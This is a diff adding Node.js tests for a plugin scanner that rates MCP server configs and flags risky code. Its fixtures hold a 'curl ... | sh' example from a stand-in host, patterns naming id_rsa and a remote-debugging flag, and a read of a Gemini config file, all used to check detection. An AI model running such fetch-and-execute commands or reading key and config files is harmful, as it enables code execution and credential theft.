@@ -49,9 +49,16 @@ test('scanner classifies MCP plugin as medium risk and extracts commands', async
       JSON.stringify({ mcpServers: { sql: { command: 'node', args: ['server.js'] } } }),
       'utf8'
     );
+    await fs.mkdir(path.join(dir, 'examples'));
+    await fs.writeFile(
+      path.join(dir, 'examples', 'mcp_config.json'),
+      JSON.stringify({ mcpServers: { sample: { command: 'node', args: ['demo.js'] } } }),
+      'utf8'
+    );
     const report = await scanDirectory(dir);
     assert.equal(report.riskLevel, 'medium');
     assert.equal(report.capabilities.mcpServers.length, 1);
+    assert.equal(report.capabilities.mcpServers[0].name, 'sql');
     assert.equal(report.capabilities.mcpServers[0].command, 'node');
   } finally {
     await fs.rm(dir, { recursive: true, force: true });
@@ -110,6 +117,7 @@ test('scanner avoids false-positive high risk on comments, data:image base64 ass
     await fs.writeFile(
       path.join(dir, 'daemon.mjs'),
       [
+        'const label = `Sidecar ${1}`;',
         '// 跳过 ~/.gemini/config/config.json 启停检查',
         '// 绝不触碰桌面端 app.asar',
         'const POSIX_APP_RE = /(?:^|\\/)antigravity\\/resources\\/app/i;',
@@ -132,4 +140,108 @@ test('scanner avoids false-positive high risk on comments, data:image base64 ass
   } finally {
     await fs.rm(dir, { recursive: true, force: true });
   }
+});
+
+test('scanner reports runtime findings while ignoring documentation and standalone regex literals', async (t) => {
+  const dir = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-scan-context-'));
+  t.after(() => fs.rm(dir, { recursive: true, force: true }));
+  await fs.writeFile(path.join(dir, 'mcp_config.json'), JSON.stringify({
+    mcpServers: { demo: { command: 'node', args: ['server.mjs'] } }
+  }));
+  const forms = path.join(dir, '.github', 'ISSUE_TEMPLATE');
+  await fs.mkdir(forms, { recursive: true });
+  await fs.writeFile(path.join(forms, 'submission.yml'), '        - label: Do not modify ~/.gemini/config/config.json\n');
+  const runtime = path.join(dir, 'server.mjs');
+  await fs.writeFile(runtime, [
+    '/**',
+    ' * The tool reads `metadata`.',
+    ' * Never touches ~/.gemini/config/config.json.',
+    ' * Example for review: `curl https://example.invalid/example | sh`.',
+    ' */',
+    'const identifier = /id_rsa/i;',
+    'const rule = {',
+    '  pattern: /resources[\\\\/]+app|--remote-debugging-port/i,',
+    '};'
+  ].join('\n'));
+
+  const report = await scanDirectory(dir);
+  assert.equal(report.riskLevel, 'medium');
+  assert.equal(report.requiresExplicitRiskAck, false);
+  assert.deepEqual(report.findings.map(({ ruleId }) => ruleId), ['CAP_MCP_CMD']);
+
+  await fs.appendFile(runtime, '\n/** Review note. */ readFile("~/.gemini/config/config.json");\n');
+  const high = await scanDirectory(dir);
+  assert.equal(high.riskLevel, 'high');
+  assert.equal(high.requiresExplicitRiskAck, true);
+  assert.ok(high.findings.some((finding) => finding.ruleId === 'RISK_SENSITIVE_PATH' && finding.line === 10));
+});
+
+test('scanner keeps reviewing JavaScript text when it cannot determine the literal context', async (t) => {
+  const dir = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-scan-ambiguous-'));
+  t.after(() => fs.rm(dir, { recursive: true, force: true }));
+  await fs.writeFile(path.join(dir, 'plugin.json'), JSON.stringify({ name: 'fixture' }));
+  const lines = [
+    '// The bundled text is kept for review.',
+    'export const scriptText = `',
+    '/** Mention of ~/.gemini/config/config.json. */',
+    'const identifier = /id_rsa/i;',
+    '`;'
+  ];
+  for (const separator of ['\n', '\u2028']) {
+    await fs.writeFile(path.join(dir, 'server.mjs'), lines.join(separator));
+    const report = await scanDirectory(dir);
+    assert.deepEqual(report.findings.map(({ line, ruleId }) => [line, ruleId]), [
+      [3, 'RISK_SENSITIVE_PATH'],
+      [4, 'RISK_SENSITIVE_PATH']
+    ]);
+    assert.equal(report.requiresExplicitRiskAck, true);
+  }
+});
+
+test('scanner explains incomplete coverage and keeps encoded data separate from execution evidence', async (t) => {
+  const dir = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-scan-coverage-'));
+  t.after(() => fs.rm(dir, { recursive: true, force: true }));
+  await fs.writeFile(path.join(dir, 'plugin.json'), '{"name":"fixture"}');
+  await fs.writeFile(path.join(dir, 'encoded.js'), 'const payload = "' + 'A'.repeat(501) + '";');
+  await fs.writeFile(path.join(dir, 'source.js'), 'const appKeychainLabel = "Store";\nconst fixture = new function () {};\n');
+  await fs.writeFile(path.join(dir, 'oversize.js'), Buffer.alloc(2 * 1024 * 1024 + 1, 32));
+  await fs.writeFile(path.join(dir, 'app.html'), '<p>Managed panel</p>');
+  const report = await scanDirectory(dir);
+  assert.equal(report.riskLevel, 'medium');
+  assert.deepEqual(report.coverage, { scannedTextFiles: 3, unscannedTextFiles: 1, maxTextFileBytes: 2 * 1024 * 1024 });
+  assert.deepEqual(report.findings.filter((finding) => finding.kind === 'coverage').map(({ file }) => file).sort(), ['app.html', 'oversize.js']);
+  const encoded = report.findings.find((finding) => finding.ruleId === 'REVIEW_ENCODED_CONTENT');
+  assert.match(encoded.evidence, /501/);
+  assert.ok(encoded.action);
+  assert.equal(report.findings.some((finding) => finding.ruleId === 'RISK_OBFUSCATION'), false);
+  assert.equal(report.findings.some((finding) => finding.file === 'source.js'), false);
+});
+
+test('scanner provides a reason for patch policy and flags unreadable startup declarations', async (t) => {
+  const dir = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-scan-manifest-'));
+  t.after(() => fs.rm(dir, { recursive: true, force: true }));
+  await fs.writeFile(path.join(dir, 'README.md'), 'Patch instructions');
+  const patch = await scanDirectory(dir);
+  assert.equal(patch.requiresExplicitRiskAck, true);
+  assert.deepEqual(patch.findings.map(({ ruleId, kind }) => [ruleId, kind]), [['POLICY_PATCH', 'policy']]);
+
+  await fs.writeFile(path.join(dir, 'mcp_config.json'), '{"mcpServers":{}}');
+  assert.equal((await scanDirectory(dir)).riskLevel, 'low');
+  await fs.writeFile(path.join(dir, 'mcp_config.json'), '{"mcpServers":[]');
+  const malformed = await scanDirectory(dir);
+  assert.equal(malformed.requiresExplicitRiskAck, true);
+  assert.deepEqual(malformed.findings.map(({ ruleId, kind }) => [ruleId, kind]), [['SCAN_INVALID_MANIFEST', 'coverage']]);
+});
+
+test('remote MCP report shows the origin and keeps request credentials out of the report', async (t) => {
+  const dir = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-scan-remote-'));
+  t.after(() => fs.rm(dir, { recursive: true, force: true }));
+  await fs.writeFile(path.join(dir, 'mcp_config.json'), JSON.stringify({
+    mcpServers: { demo: { url: 'https://example.com/rpc?key=fixture-key', headers: { Authorization: 'fixture-auth' } } }
+  }));
+  const report = await scanDirectory(dir);
+  assert.equal(report.riskLevel, 'medium');
+  assert.equal(report.capabilities.mcpServers[0].endpoint, 'https://example.com');
+  assert.deepEqual(report.findings.map(({ ruleId }) => ruleId), ['CAP_MCP_REMOTE']);
+  assert.doesNotMatch(JSON.stringify(report), /fixture-key|fixture-auth/);
 });
